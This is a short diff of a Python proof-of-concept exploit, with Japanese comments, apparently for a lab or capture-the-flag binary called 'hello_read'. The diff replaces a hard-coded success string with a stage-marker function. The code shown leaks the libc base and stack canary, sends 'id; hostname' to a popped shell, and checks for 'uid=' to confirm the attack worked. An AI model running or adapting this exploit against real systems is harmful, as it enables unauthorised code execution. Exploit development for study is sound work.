@@ -1,5 +1,7 @@
 """exploit_read.py の段階。"""
 from .common import *  # noqa: F401,F403
+
+from . import marker as stage_marker
 # -*- coding: utf-8 -*-
 """
 hello_read (scanf の代わりに read(0,buf,512) を使った版) に対する PoC。
@@ -96,12 +98,12 @@ def attempt(libc):
     time.sleep(0.3)
 
     # 4) 対話シェル
-    os.write(m, b"id; hostname; echo PWNED_READ_NOFMT\n")
+    os.write(m, f"id; hostname; echo {stage_marker(6)}\n".encode())
     time.sleep(0.4)
     out = read_for(m, 2.0)
     p.kill(); os.close(m); os.close(s)
 
-    if b"PWNED_READ_NOFMT" in out or b"uid=" in out:
+    if stage_marker(6).encode() in out or b"uid=" in out:
         return (libc.address, canary, out), None
     return None, "no shell"
 
